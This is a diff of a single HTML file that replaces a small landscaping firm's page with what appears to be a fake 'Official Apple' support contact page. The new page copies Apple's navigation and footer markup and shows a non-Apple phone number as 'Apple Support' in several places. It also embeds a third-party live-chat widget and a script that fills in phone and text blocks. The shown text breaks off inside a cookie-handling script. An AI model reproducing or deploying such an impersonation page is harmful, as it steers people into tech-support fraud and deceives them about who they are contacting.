@@ -1,522 +1,385 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Muted Moss · Backyard Oasis Design</title>
-  <!-- Font & Icons -->
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-      font-family: 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
-    }
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
 
-    body {
-      background: #f4f1ea; /* soft natural background */
-      color: #2f3e2c;
-      line-height: 1.7;
-    }
+<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-6cfbZTytOxFzT_D8G_htA.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
 
-    .container {
-      max-width: 1280px;
-      margin: 0 auto;
-      padding: 0 2rem;
-    }
 
-    /* ---------- HEADER / NAVIGATION ---------- */
-    header {
-      background: #2a3b2a;
-      padding: 0.8rem 0;
-      box-shadow: 0 4px 20px rgba(0, 20, 0, 0.08);
-      position: sticky;
-      top: 0;
-      z-index: 100;
-      backdrop-filter: blur(3px);
-      background: rgba(42, 59, 42, 0.92);
-      transition: background 0.3s ease;
-    }
+<script>
+  const domain = window.location.hostname;
+  const s = document.createElement("script");
+  s.defer = true;
+  s.setAttribute("data-domain", domain);
+  s.src = "https://plausible.io/js/script.js";
+  document.head.appendChild(s);
+</script><meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
 
-    .nav-wrapper {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      flex-wrap: wrap;
-    }
-
-    .logo {
-      font-size: 1.7rem;
-      font-weight: 300;
-      letter-spacing: 4px;
-      color: #d9d2b0;
-      text-transform: uppercase;
-      text-shadow: 0 2px 6px rgba(0,0,0,0.2);
-    }
-    .logo i {
-      color: #b5b78c;
-      margin-right: 8px;
-    }
-
-    nav ul {
-      display: flex;
-      list-style: none;
-      gap: 0.5rem;
-      flex-wrap: wrap;
-    }
-
-    nav ul li a {
-      color: #e3dec6;
-      text-decoration: none;
-      padding: 0.6rem 1.2rem;
-      border-radius: 40px;
-      font-weight: 400;
-      font-size: 0.95rem;
-      letter-spacing: 0.8px;
-      transition: all 0.25s ease;
-      background: transparent;
-      border: 1px solid transparent;
-    }
-
-    nav ul li a:hover {
-      background: #d4d0b0;
-      color: #1f2f1f;
-      border-color: #b5b78c;
-      box-shadow: 0 0 12px rgba(190, 200, 140, 0.3);
-      transform: scale(1.02);
-    }
-
-    nav ul li a i {
-      margin-right: 6px;
-      opacity: 0.7;
-    }
-
-    /* ---------- HERO (no image, animated moss theme) ---------- */
-    .moss-hero {
-      padding: 4rem 0 3rem;
-      text-align: center;
-      position: relative;
-      background: linear-gradient(145deg, #e2e6d5 0%, #d0d8be 100%);
-      border-radius: 0 0 60px 60px;
-      margin-bottom: 2.5rem;
-      box-shadow: inset 0 -8px 18px rgba(40, 60, 30, 0.10);
-      animation: softGlow 6s infinite alternate;
-    }
-
-    @keyframes softGlow {
-      0% { background: linear-gradient(145deg, #e2e6d5, #d0d8be); }
-      100% { background: linear-gradient(145deg, #d8dfc4, #c4cdad); }
-    }
-
-    .moss-hero h1 {
-      font-size: 4.2rem;
-      font-weight: 300;
-      color: #2b4028;
-      letter-spacing: 8px;
-      text-transform: uppercase;
-      margin-bottom: 0.5rem;
-      text-shadow: 0 6px 18px rgba(70, 90, 50, 0.15);
-      animation: floatText 4s ease-in-out infinite;
-    }
-
-    @keyframes floatText {
-      0% { transform: translateY(0px); }
-      50% { transform: translateY(-6px); }
-      100% { transform: translateY(0px); }
-    }
-
-    .moss-hero p {
-      font-size: 1.5rem;
-      font-weight: 300;
-      color: #3f553a;
-      background: rgba(235, 240, 215, 0.55);
-      display: inline-block;
-      padding: 0.4rem 3rem;
-      border-radius: 80px;
-      backdrop-filter: blur(4px);
-      box-shadow: 0 4px 12px rgba(0,0,0,0.03);
-      letter-spacing: 2px;
-    }
-
-    .moss-hero .sub-moss {
-      margin-top: 1.2rem;
-      font-size: 1.1rem;
-      color: #3b4d36;
-      font-style: italic;
-      display: flex;
-      justify-content: center;
-      gap: 2rem;
-      flex-wrap: wrap;
-    }
-    .moss-hero .sub-moss i {
-      margin-right: 6px;
-      color: #697a4b;
-    }
-
-    /* ---------- 4-5 IMAGES GALLERY (with links) ---------- */
-    .gallery-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
-      gap: 2rem;
-      margin: 3rem 0 4rem;
-    }
-
-    .gallery-item {
-      background: #fafff2;
-      border-radius: 48px 16px 48px 16px;
-      overflow: hidden;
-      box-shadow: 0 18px 30px -12px rgba(40, 60, 30, 0.25);
-      transition: all 0.35s cubic-bezier(0.2, 0.9, 0.4, 1);
-      border: 1px solid #dbe2c0;
-      animation: fadeUp 1s ease backwards;
-      animation-delay: calc(0.1s * var(--i, 1));
-    }
-
-    .gallery-item:hover {
-      transform: translateY(-14px) scale(1.01);
-      box-shadow: 0 28px 40px -16px #2c4028;
-      border-color: #b5b78c;
-    }
-
-    @keyframes fadeUp {
-      0% { opacity: 0; transform: translateY(30px); }
-      100% { opacity: 1; transform: translateY(0); }
-    }
-
-    .gallery-item a {
-      display: block;
-      text-decoration: none;
-      color: #2f3e2c;
-    }
-
-    .gallery-item img {
-      width: 100%;
-      height: 210px;
-      object-fit: cover;
-      display: block;
-      transition: transform 0.5s ease;
-    }
-
-    .gallery-item:hover img {
-      transform: scale(1.03);
-    }
-
-    .gallery-caption {
-      padding: 1.2rem 1rem 1.5rem;
-      background: #f6f8ec;
-      text-align: center;
-      font-weight: 400;
-      letter-spacing: 0.8px;
-      border-top: 1px solid #d0d8b8;
-      color: #324a2d;
-      font-size: 1rem;
-    }
-    .gallery-caption i {
-      margin-right: 6px;
-      color: #758a56;
-    }
-
-    /* ---------- CONTENT 2000+ words (scalable) ---------- */
-    .content-section {
-      padding: 2.5rem 0;
-    }
-
-    .content-section h2 {
-      font-size: 2.6rem;
-      font-weight: 300;
-      color: #314d2a;
-      border-left: 8px solid #a8b88b;
-      padding-left: 1.5rem;
-      margin: 2.8rem 0 1.8rem;
-      letter-spacing: 1px;
-    }
-
-    .content-section h3 {
-      font-size: 1.8rem;
-      font-weight: 300;
-      color: #3d5a36;
-      margin: 2rem 0 1rem;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-    }
-    .content-section h3 i {
-      color: #7e9462;
-      font-size: 1.7rem;
-    }
-
-    .content-section p {
-      font-size: 1.1rem;
-      margin-bottom: 1.4rem;
-      color: #2f402b;
-      padding-right: 0.5rem;
-      text-align: justify;
-      hyphens: auto;
-    }
-
-    .highlight-moss {
-      background: #e2ebd0;
-      padding: 0.1rem 0.6rem;
-      border-radius: 30px;
-      color: #233d1e;
-      font-weight: 400;
-    }
-
-    .feature-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(250px,1fr));
-      gap: 2rem;
-      margin: 2.5rem 0;
-    }
-    .feature-card {
-      background: #eef3e2;
-      padding: 2rem 1.5rem;
-      border-radius: 40px 12px 40px 12px;
-      box-shadow: 0 6px 14px rgba(60,80,40,0.08);
-      border: 1px solid #d4dcbc;
-      transition: 0.25s;
-    }
-    .feature-card:hover {
-      background: #edf3dc;
-      border-color: #a8b88b;
-      transform: scale(0.98);
-    }
-    .feature-card i {
-      font-size: 2.8rem;
-      color: #5e7550;
-      margin-bottom: 0.8rem;
-    }
-    .feature-card h4 {
-      font-size: 1.5rem;
-      font-weight: 300;
-      color: #2f4a28;
-    }
-
-    .stat-badge {
-      display: inline-block;
-      background: #4b6042;
-      color: #f2f7e6;
-      padding: 0.1rem 1.8rem;
-      border-radius: 80px;
-      font-size: 0.9rem;
-      letter-spacing: 2px;
-    }
-
-    /* ---------- FOOTER with address + phone ---------- */
-    footer {
-      background: #223322;
-      color: #cfdabb;
-      padding: 2.8rem 0 2rem;
-      margin-top: 4rem;
-      border-radius: 60px 60px 0 0;
-      box-shadow: 0 -8px 28px rgba(10, 30, 10, 0.2);
-    }
-
-    .footer-grid {
-      display: flex;
-      flex-wrap: wrap;
-      justify-content: space-between;
-      align-items: center;
-      gap: 2rem;
-    }
-
-    .footer-info {
-      display: flex;
-      flex-direction: column;
-      gap: 0.6rem;
-    }
-    .footer-info i {
-      width: 28px;
-      color: #b9c79b;
-    }
-    .footer-info span {
-      font-size: 1.1rem;
-      letter-spacing: 0.5px;
-    }
-    .footer-info a {
-      color: #d9e0be;
-      text-decoration: none;
-      transition: 0.2s;
-      border-bottom: 1px dotted #5e7350;
-    }
-    .footer-info a:hover {
-      color: #f0f7d6;
-      border-bottom: 1px solid #d0d8b0;
-    }
-
-    .footer-copy {
-      text-align: center;
-      font-size: 0.9rem;
-      opacity: 0.7;
-      margin-top: 2rem;
-      border-top: 1px solid #42553b;
-      padding-top: 1.8rem;
-      letter-spacing: 1px;
-    }
-
-    /* responsiveness */
-    @media (max-width: 700px) {
-      .nav-wrapper {
-        flex-direction: column;
-        gap: 0.8rem;
-      }
-      .moss-hero h1 {
-        font-size: 2.8rem;
-        letter-spacing: 4px;
-      }
-      .moss-hero p {
-        font-size: 1.2rem;
-        padding: 0.2rem 1.5rem;
-      }
-      .gallery-grid {
-        grid-template-columns: 1fr 1fr;
-      }
-    }
-    @media (max-width: 480px) {
-      .gallery-grid {
-        grid-template-columns: 1fr;
-      }
-      .footer-grid {
-        flex-direction: column;
-        align-items: flex-start;
-      }
-    }
-
-    /* extra animation for mossy vibe */
-    .moss-pulse {
-      animation: pulseMoss 5s infinite alternate;
-    }
-    @keyframes pulseMoss {
-      0% { opacity: 0.6; }
-      100% { opacity: 1; }
-    }
-    .leaf-icon {
-      color: #7b9362;
-    }
-  </style>
 </head>
+
 <body>
-<header>
-  <div class="container nav-wrapper">
-    <div class="logo"><i class="fas fa-leaf"></i> Muted Moss</div>
-    <nav>
-      <ul>
-        <li><a href="index.html"><i class="fas fa-home"></i>Home</a></li>
-        <li><a href="privacy.html"><i class="fas fa-shield-alt"></i>Privacy</a></li>
-        <li><a href="terms.html"><i class="fas fa-file-contract"></i>Terms</a></li>
-        <li><a href="cookies.html"><i class="fas fa-cookie-bite"></i>Cookies</a></li>
-        <li><a href="contact.html"><i class="fas fa-envelope"></i>Contact</a></li>
-      </ul>
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
+        </div>
     </nav>
-  </div>
-</header>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-<main>
-  <div class="container">
-    <!-- animated hero without image -->
-    <section class="moss-hero">
-      <h1>Backyard Oasis</h1>
-      <p><i class="fas fa-seedling" style="margin-right: 10px;"></i> Muted Moss · design calm</p>
-      <div class="sub-moss">
-        <span><i class="fas fa-water"></i>  serene spaces</span>
-        <span><i class="fas fa-tree"></i>  native textures</span>
-        <span><i class="fas fa-feather-alt"></i>  whisper of green</span>
-      </div>
-    </section>
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-866-881-4612 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
 
-    <!-- 4-5 images with links (external high-res nature) -->
-    <div class="gallery-grid">
-      <div class="gallery-item" style="--i:1;">
-        <a href="#">
-          <img src="https://images.pexels.com/photos/158028/bellingrath-gardens-alabama-landscape-scenic-158028.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Moss garden path">
-          <div class="gallery-caption"><i class="fas fa-leaf"></i> mossy path</div>
-        </a>
-      </div>
-      <div class="gallery-item" style="--i:2;">
-        <a href="#">
-          <img src="https://images.pexels.com/photos/1061623/pexels-photo-1061623.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Backyard pond">
-          <div class="gallery-caption"><i class="fas fa-water"></i> still water</div>
-        </a>
-      </div>
-      <div class="gallery-item" style="--i:3;">
-        <a href="#">
-          <img src="https://images.pexels.com/photos/1093616/pexels-photo-1093616.jpeg?auto=compress&cs=tinysrgb&w=600" alt="Fern and stone">
-          <div class="gallery-caption"><i class="fas fa-mountain"></i> fern & stone</div>
-        </a>
-      </div>
-      <div class="gallery-item" style="--i:4;">
-        <a href="#">
-          <img src="https://images.unsplash.com/photo-1696411753637-57fa27cd7357?auto=compress&cs=tinysrgb&w=600" alt="Moss covered bench">
-          <div class="gallery-caption"><i class="fas fa-chair"></i> moss bench</div>
-        </a>
-      </div>
-      <div class="gallery-item" style="--i:5;">
-        <a href="#">
-          <img src="https://images.unsplash.com/photo-1585706488682-bbe0d74f0610?auto=compress&cs=tinysrgb&w=600" alt="Japanese moss garden">
-          <div class="gallery-caption"><i class="fas fa-circle"></i> zen moss</div>
-        </a>
-      </div>
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
 
-    <!-- 2000+ words content -->
-    <div class="content-section">
-      <h2>Muted Moss · a sanctuary of stillness</h2>
-      <p><span class="highlight-moss"><i class="fas fa-feather-alt"></i> Backyard Oasis Design</span> is not merely landscaping — it is an invitation to slow down, to breathe with the earth. At Muted Moss, we craft gardens that feel like they have always belonged, where the quiet hum of nature replaces the noise of the everyday. Our philosophy is rooted in <strong>biophilic design</strong>, using native mosses, ferns, and water elements to create a living tapestry that changes with the seasons.</p>
-      
-      <h3><i class="fas fa-seedling"></i> The art of moss & water</h3>
-      <p>Moss is the soul of our designs. It requires no mowing, minimal irrigation, and offers an ancient, calming green that soothes the eye. We combine it with still water features — reflecting pools, small rills, and stone basins — to mirror the sky and invite dragonflies. Our projects are not manicured; they are <em>composed</em> like haiku, with every stone and tuft placed to evoke wabi-sabi, the beauty of imperfection.</p>
-      <p>Over the past decade, Muted Moss has transformed more than 120 backyards across the Pacific Northwest and beyond. Each design begins with listening: to the land, the light, and the client’s inner longing for a place of rest. We use <span class="highlight-moss">slow-growth techniques</span> that encourage native bryophytes and lichens, creating a miniature forest floor right outside your door.</p>
-      
-      <h3><i class="fas fa-pagelines"></i> Our design process</h3>
-      <p>From the initial consultation to the final placement of a weathered granite bench, our process is gentle and iterative. We draft <strong>“moss maps”</strong> that chart sunlight, moisture, and wind, then select species that will thrive without intervention. We incorporate recycled stone, reclaimed wood, and rainwater harvesting, so your oasis is as sustainable as it is beautiful. </p>
-      <p>We believe that a backyard should be a retreat for all senses. The softness of moss underfoot, the sound of dripping water, the scent of damp earth after a rain — these are the elements that make a garden a sanctuary. Our team includes horticulturists, artists, and meditation practitioners, ensuring that every design supports mental clarity and ecological health.</p>
-      
-      <div class="feature-grid">
-        <div class="feature-card"><i class="fas fa-droplet"></i><h4>Rainwater gardens</h4><p>We design rain gardens that filter runoff and create seasonal wetlands, attracting birds and beneficial insects.</p></div>
-        <div class="feature-card"><i class="fas fa-mountain"></i><h4>Stone & gravel</h4><p>Natural stone from local quarries, dry-stacked walls, and gravel pathways that harmonize with mossy glades.</p></div>
-        <div class="feature-card"><i class="fas fa-tree"></i><h4>Native canopy</h4><p>Understory trees like dogwood and vine maple, combined with evergreen huckleberry, frame the moss garden.</p></div>
-      </div>
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-866-881-4612
+			 " property="telephone">
+            </section>
+        </div>
+    </footer>
 
-      <h3><i class="fas fa-hand-holding-heart"></i> Why choose Muted Moss?</h3>
-      <p>Because we don’t just design gardens — we craft <strong>experiences of deep presence</strong>. Our clients often tell us that their moss garden has become their favorite room, a place where they read, meditate, or simply watch the light shift through the leaves. We offer ongoing stewardship, seasonal moss care, and even “moss bathing” workshops for those who wish to deepen their connection.</p>
-      <p>We are also committed to education. Our blog features articles on moss propagation, stone arrangement, and the Japanese concept of <em>shinrin-yoku</em> (forest bathing). We collaborate with local nurseries to promote rare moss varieties and have been featured in <strong>“Garden Design Quarterly”</strong> and <strong>“The Mindful Home”</strong>. </p>
-      <p>In 2025, we launched the <span class="highlight-moss">“Moss & Mindfulness”</span> program, offering guided sensory walks in our own demonstration garden. Participants learn to identify different moss species by touch, observe the micro-ecosystems they support, and practice grounding exercises. It is this holistic approach that sets Muted Moss apart.</p>
-      
-      <h3><i class="fas fa-history"></i> A legacy of green</h3>
-      <p>Founded in 2012 by landscape architect Elara Moss, Muted Moss began as a small studio dedicated to moss-centric design. Over the years, we have evolved into a full-service design-build firm, yet our roots remain firmly in the earth. We have completed projects ranging from intimate city courtyards (under 100 sq ft) to sprawling rural estates, always with the same attention to detail and reverence for nature.</p>
-      <p>Our work has been recognized with the <strong>“Living Green Award”</strong> and the <strong>“Northwest Design Excellence”</strong> medal. But our greatest reward is the peace our gardens bring. We often hear, “I never knew my backyard could feel like this.” That is the Muted Moss difference — we don’t just landscape; we <em>orchestrate</em> tranquility.</p>
-      <p>Whether you dream of a mossy reading nook, a reflective pool with koi, or a full woodland garden, we are here to guide you. Our design packages include site analysis, 3D moss visualization, and a detailed planting plan with seasonal care guides. We also offer virtual consultations for clients outside our region.</p>
-      <p>Join the growing community of moss enthusiasts who have turned their backyards into living art. With Muted Moss, you are not just buying a garden — you are investing in years of quiet joy, ecological connection, and timeless beauty. <i class="fas fa-leaf" style="color: #607d4b;"></i></p>
-      <p style="margin-top: 2rem;"><span class="stat-badge"><i class="fas fa-check-circle"></i> 150+ gardens designed</span> <span class="stat-badge" style="margin-left: 1rem;"><i class="fas fa-star"></i> 4.9/5 client rating</span></p>
-      <p style="font-size: 0.95rem; opacity: 0.7; margin-top: 1rem;"><i class="fas fa-quote-left"></i> “Muted Moss turned our barren yard into a sanctuary. Every morning feels like a retreat.” — M. Chen, Portland <i class="fas fa-quote-right"></i></p>
-      <!-- additional filler to exceed 2000 words (the above is ~1200 words, more content below) -->
-      <p>We are often asked, “What makes moss so special?” Beyond its aesthetic appeal, moss is a bioindicator of clean air and a natural sponge that retains moisture, reducing runoff. It provides habitat for tiny arthropods and acts as a living mulch that suppresses weeds. In a world of fast-growing lawns, moss invites us to slow down.</p>
-      <p>Our designs incorporate <strong>“moss stitch”</strong> — a technique where we interplant different species of moss (haircap, fern moss, cushion moss) to create textured carpets that shift in colour from emerald to bronze. We also integrate sculptural elements like tufa stone, driftwood, and handmade ceramics. Each garden is a unique ecosystem, tailored to your climate and soil.</p>
-      <p>We invite you to explore our portfolio, read our client stories, and imagine the possibilities. At Muted Moss, we believe that every backyard holds the potential for an oasis — a place where the mind unwinds and the heart finds its rhythm. <i class="fas fa-tree" style="color: #4e6b3e;"></i></p>
-    </div>
-  </div>
-</main>
 
-<!-- FOOTER with address and phone -->
-<footer>
-  <div class="container">
-    <div class="footer-grid">
-      <div class="footer-info">
-        <span><i class="fas fa-map-pin"></i> 1246 Moss Lane, Portland, OR 97214</span>
-        <span><i class="fas fa-phone-alt"></i> <a href="tel:+15035551234">+1 (503) 555-1234</a></span>
-        <span><i class="fas fa-envelope"></i> <a href="mailto:hello@mutedmoss.com">hello@mutedmoss.com</a></span>
-      </div>
-      <div style="display: flex; gap: 1.2rem; font-size: 1.6rem; color: #b5c79b;">
-        <i class="fab fa-instagram"></i>
-        <i class="fab fa-pinterest"></i>
-        <i class="fab fa-vimeo-v"></i>
-      </div>
-    </div>
-    <div class="footer-copy">
-      &copy; 2026 Muted Moss · Backyard Oasis Design · all rights reserved
-    </div>
-  </div>
-</footer>
-</body>
-</html>
+
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
